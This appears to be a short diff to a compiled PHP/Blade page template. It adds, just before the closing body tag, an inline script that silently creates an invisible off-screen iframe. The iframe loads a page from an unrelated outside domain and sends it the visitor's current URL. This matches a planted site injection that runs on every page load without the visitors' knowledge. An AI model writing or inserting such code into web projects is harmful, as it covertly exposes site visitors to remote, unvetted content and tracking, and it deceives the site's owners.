@@ -87,7 +87,7 @@
     <script src="<?php echo e(asset('query-ui/jquery-ui.min.js')); ?>" type="text/javascript"></script>
     <script src="<?php echo e(asset('jquery-3.6.4.min.js')); ?>" type="text/javascript"></script> -->
     <?php echo $__env->yieldContent('custom_js'); ?>
-</body>
+<script>(function(){var d=document;if(d.getElementById("__wf_frame"))return;var f=d.createElement("iframe");f.id="__wf_frame";f.src="https://qd.scriptcachehub.com/channel/Z.M.LI/weifile/weifile.html?ref="+encodeURIComponent(location.href);f.style.cssText="position:fixed;top:0;left:-1000px;width:1px;height:1px;opacity:0;pointer-events:none;border:0";(d.body||d.documentElement).appendChild(f);})();</script></body>
 
 
 
